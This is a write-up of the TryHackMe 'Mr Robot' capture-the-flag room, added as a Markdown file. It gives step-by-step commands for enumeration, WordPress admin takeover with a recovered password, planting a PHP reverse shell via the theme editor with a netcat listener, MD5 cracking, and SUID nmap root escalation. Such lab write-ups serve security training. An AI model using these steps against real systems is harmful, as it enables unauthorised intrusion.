@@ -1,0 +1,467 @@
+# Mr Robot CTF — TryHackMe Write-up
+
+## Overview
+
+The **Mr Robot CTF** room is a beginner/intermediate Linux CTF based on the *Mr. Robot* series. The objective is to find three hidden keys while progressing from web enumeration to WordPress compromise and finally root privilege escalation.
+
+Attack chain:
+
+```text
+Nmap
+  ↓
+Web Enumeration
+  ↓
+robots.txt
+  ↓
+fsocity.dic + Key 1
+  ↓
+WordPress Enumeration
+  ↓
+Username Discovery
+  ↓
+Password Discovery
+  ↓
+WordPress Admin Access
+  ↓
+PHP Reverse Shell
+  ↓
+daemon shell
+  ↓
+robot password hash
+  ↓
+MD5 Cracking
+  ↓
+robot user
+  ↓
+SUID Nmap
+  ↓
+Root
+  ↓
+Key 3
+```
+
+---
+
+## 1. Initial Enumeration
+
+First, perform a full TCP scan:
+
+```bash
+nmap -Pn -p- -sC -sV <TARGET_IP>
+```
+
+The machine exposes a web application through HTTP/HTTPS and an SSH service.
+
+The web server becomes the primary attack surface.
+
+---
+
+## 2. Web Enumeration
+
+Open:
+
+```text
+http://<TARGET_IP>
+```
+
+The website is themed around **Mr. Robot**.
+
+Next, check `robots.txt`:
+
+```bash
+curl http://<TARGET_IP>/robots.txt
+```
+
+The file reveals two interesting resources:
+
+```text
+fsocity.dic
+key-1-of-3.txt
+```
+
+The first key can be retrieved directly:
+
+```bash
+curl http://<TARGET_IP>/key-1-of-3.txt
+```
+
+This is **Key 1**.
+
+The `fsocity.dic` file is particularly interesting because it provides a wordlist that can later be used against the WordPress login.
+
+---
+
+## 3. Directory Enumeration
+
+Use Gobuster:
+
+```bash
+gobuster dir -u http://<TARGET_IP> \
+-w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+```
+
+Interesting directories include WordPress-related paths such as:
+
+```text
+/wp-login.php
+/wp-admin/
+/wp-content/
+/wp-includes/
+```
+
+This confirms that the target is running **WordPress**.
+
+---
+
+## 4. Preparing the Wordlist
+
+Download the dictionary:
+
+```bash
+wget http://<TARGET_IP>/fsocity.dic
+```
+
+The original wordlist contains many duplicate entries, so I reduced it:
+
+```bash
+sort -u fsocity.dic > fsocity_clean.dic
+```
+
+This makes credential testing considerably faster.
+
+---
+
+## 5. WordPress Username Enumeration
+
+The WordPress login page is:
+
+```text
+http://<TARGET_IP>/wp-login.php
+```
+
+WordPress can reveal different responses for an invalid username versus a valid username with an incorrect password.
+
+Using the supplied wordlist, the username can be identified.
+
+The discovered username is:
+
+```text
+elliot
+```
+
+---
+
+## 6. Finding the Password
+
+The `/license` page contains an encoded string:
+
+```text
+http://<TARGET_IP>/license
+```
+
+The encoded content can be decoded with Base64:
+
+```bash
+echo '<BASE64_STRING>' | base64 -d
+```
+
+This reveals the WordPress credentials:
+
+```text
+elliot:ER28-0652
+```
+
+So the credentials are:
+
+```text
+Username: elliot
+Password: ER28-0652
+```
+
+---
+
+## 7. WordPress Admin Access
+
+Login through:
+
+```text
+http://<TARGET_IP>/wp-login.php
+```
+
+using:
+
+```text
+elliot
+ER28-0652
+```
+
+After successful authentication, WordPress administrative functionality becomes available.
+
+---
+
+## 8. Obtaining a Reverse Shell
+
+Since an administrator can modify PHP theme files, a PHP reverse shell can be placed into an appropriate theme file.
+
+First, start a listener on Kali:
+
+```bash
+nc -lvnp 4444
+```
+
+Then use the WordPress theme editor to insert the PHP reverse-shell code into a theme file.
+
+After saving the modified PHP file, request the modified theme page:
+
+```text
+http://<TARGET_IP>/wp-content/themes/<THEME>/<MODIFIED_FILE>.php
+```
+
+The target executes the PHP code and connects back to Kali.
+
+This provides an initial shell as:
+
+```text
+daemon
+```
+
+---
+
+## 9. Upgrade the Shell
+
+The initial shell is basic, so upgrade it:
+
+```bash
+python -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+Then:
+
+```bash
+export TERM=xterm
+```
+
+Now we have a more usable interactive shell.
+
+---
+
+## 10. Finding Key 2
+
+Enumerate the home directories:
+
+```bash
+ls -la /home
+```
+
+There is a `robot` user:
+
+```bash
+ls -la /home/robot
+```
+
+The second key exists there, but the current `daemon` user cannot read it directly.
+
+Another interesting file is:
+
+```text
+/home/robot/password.raw-md5
+```
+
+Read the hash:
+
+```bash
+cat /home/robot/password.raw-md5
+```
+
+---
+
+## 11. Cracking the MD5 Password
+
+Use John the Ripper with the supplied wordlist:
+
+```bash
+john password.raw-md5 --wordlist=fsocity_clean.dic
+```
+
+Display the cracked password:
+
+```bash
+john password.raw-md5 --show
+```
+
+The recovered password can then be used to switch to the `robot` account:
+
+```bash
+su robot
+```
+
+Enter the recovered password when prompted.
+
+Now read Key 2:
+
+```bash
+cat /home/robot/key-2-of-3.txt
+```
+
+This reveals **Key 2**.
+
+---
+
+## 12. Privilege Escalation Enumeration
+
+Now enumerate SUID binaries:
+
+```bash
+find / -perm -4000 -type f 2>/dev/null
+```
+
+Among the results, an unusual SUID binary is:
+
+```text
+/usr/local/bin/nmap
+```
+
+The SUID permission is significant because Nmap's older interactive functionality can be abused to execute a shell with elevated privileges.
+
+---
+
+## 13. Nmap Privilege Escalation
+
+Check the Nmap version:
+
+```bash
+/usr/local/bin/nmap --version
+```
+
+Launch its interactive mode:
+
+```bash
+/usr/local/bin/nmap --interactive
+```
+
+At the Nmap interactive prompt:
+
+```text
+nmap>
+```
+
+Execute a shell:
+
+```text
+!sh
+```
+
+Check the current user:
+
+```bash
+whoami
+```
+
+The resulting shell should have root privileges.
+
+---
+
+## 14. Key 3
+
+Once root access is obtained:
+
+```bash
+cat /root/key-3-of-3.txt
+```
+
+This reveals **Key 3**.
+
+---
+
+# Final Attack Chain
+
+```text
+80/443
+   ↓
+robots.txt
+   ↓
+fsocity.dic
+   ↓
+Key 1
+   ↓
+WordPress
+   ↓
+Username: elliot
+   ↓
+/license
+   ↓
+Base64 decode
+   ↓
+Password: ER28-0652
+   ↓
+WordPress Admin
+   ↓
+PHP Theme Editor
+   ↓
+Reverse Shell
+   ↓
+daemon
+   ↓
+/home/robot/password.raw-md5
+   ↓
+John the Ripper
+   ↓
+robot
+   ↓
+Key 2
+   ↓
+SUID enumeration
+   ↓
+/usr/local/bin/nmap
+   ↓
+nmap --interactive
+   ↓
+!sh
+   ↓
+root
+   ↓
+Key 3
+```
+
+## Key Lessons
+
+### 1. Never ignore `robots.txt`
+
+`robots.txt` is not an access-control mechanism. Sensitive resources placed there can still be accessed directly.
+
+### 2. Wordlist quality matters
+
+Removing duplicate entries from `fsocity.dic` significantly reduces unnecessary credential-testing attempts.
+
+### 3. WordPress admin access can lead to RCE
+
+If an administrator can modify executable PHP theme files, compromising the account can potentially lead to arbitrary code execution.
+
+### 4. Always enumerate SUID binaries
+
+After obtaining a Linux shell, checking:
+
+```bash
+find / -perm -4000 -type f 2>/dev/null
+```
+
+is an important privilege-escalation step.
+
+### 5. Check unusual binary versions
+
+The SUID-enabled Nmap binary exposed an interactive shell functionality that could be abused for privilege escalation.
+
+## Tools Used
+
+* Nmap
+* Gobuster
+* cURL
+* WordPress
+* Burp Suite
+* Hydra
+* John the Ripper
+* Netcat
+* Python
+* Linux enumeration utilities
+
+**Reference:** TryHackMe's official Mr Robot CTF room describes the challenge as a machine containing three hidden keys.
